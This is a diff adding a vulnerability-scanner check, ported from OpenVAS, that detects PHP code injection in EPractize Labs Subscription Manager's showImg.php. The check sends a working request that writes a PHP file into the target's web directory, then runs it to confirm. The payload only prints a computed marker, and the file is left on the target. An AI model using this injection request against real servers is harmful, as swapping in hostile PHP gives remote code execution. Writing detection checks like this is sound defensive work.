@@ -1,0 +1,123 @@
+# EPractize Labs Subscription Manager — PHP code injection through showImg.php (db and email parameters)
+#
+# showImg.php writes the email parameter into the file named by the db parameter inside the web directory, with
+# no check on either value: a .php name and a PHP snippet as email create a script that the server runs.
+#
+# Detection (QoD 97, intrusive: one small file is written to the web directory): under /Subscribe, /subscribe
+# and the web root, index.php must contain "<title> Mailing List" and "eplform"; then
+# GET <dir>/showImg.php?db=noctis<random>.php&email=<?php print "NOCTIS".(A*B); ?> (A, B random) must answer
+# 200, and GET <dir>/noctis<random>.php must return NOCTIS<A*B>. Only a server that runs the written file
+# computes the product, so a server that stores and serves the source (which holds the factors) is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_EPractize_Subscription_Manager_50919.nasl (GPL-2.0-only); same
+# requests. Deviation (benign proof): the NASL writes phpinfo() and matches its output; this feed writes a
+# print of a computed marker. The file cannot be removed by the scan; its name is in the finding.
+uid: 13358b3f-489d-4e6e-a7fd-3586647ce8a5
+name: "EPractize Labs Subscription Manager showImg.php PHP code injection"
+description: |
+  The showImg.php script of EPractize Labs Subscription Manager writes its email parameter into a file whose
+  name comes from its db parameter, inside the web directory, without checking either value. A .php name and
+  a PHP snippet create a script that the server then runs.
+
+  This check recognises the application, writes a small PHP file whose output is the product of two random
+  numbers, then requests it. The issue is reported when the reply holds the product, which only a server
+  running the file can compute. The file is left on the target and its name is given in the finding so it can
+  be deleted.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [epractize, subscription-manager, code-injection, file-write, rce, php, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2012/gb_EPractize_Subscription_Manager_50919.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/50919"
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: "" + a, b: "" + b, want: "NOCTIS" + (a * b), file: "noctis" + rand_hex(6) + ".php" }
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/Subscribe", "/subscribe", ""]
+
+  - id: init-write
+    action: set_var
+    var_name: wr
+    var_value: {connected: false, banner: ""}
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {status: 0, body: ""}
+
+  - id: index-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: page
+
+  - id: gate
+    action: script
+    store_as: g
+    code: |
+      #{ ok: page.status == 200 && type_of(page.body) == "string" && stridx(page.body, "<title> Mailing List") >= 0 && stridx(page.body, "eplform") >= 0 }
+
+  - id: write-file
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/showImg.php?db={{sc.file}}&email=%3C?php%20print%20%22NOCTIS%22.({{sc.a}}*{{sc.b}});%20?%3E HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    condition: "g.ok"
+    store_as: wr
+
+  - id: written
+    action: script
+    store_as: w
+    code: |
+      #{ ok: g.ok && wr.connected && type_of(wr.banner) == "string" && ereg("^HTTP/1\\.[01] 200", wr.banner) }
+
+  - id: run-file
+    action: http_request
+    method: GET
+    path: "{{dir}}/{{sc.file}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "w.ok"
+    store_as: run
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: w.ok && run.status == 200 && type_of(run.body) == "string" && stridx(run.body, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "EPractize Labs Subscription Manager showImg.php PHP code injection"
+        description: "A request to showImg.php wrote a PHP file into the web directory, and requesting it returned the product of two random numbers computed by the server: arbitrary PHP can be written and run. The test file noctis<random>.php was left on the target and must be deleted."
+        remediation: "Remove or replace Subscription Manager (no fixed release is known), and delete the leftover test file from the web directory."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET {{dir}}/showImg.php wrote {{sc.file}}, and GET {{dir}}/{{sc.file}} returned {{sc.want}}"
+      stop: true
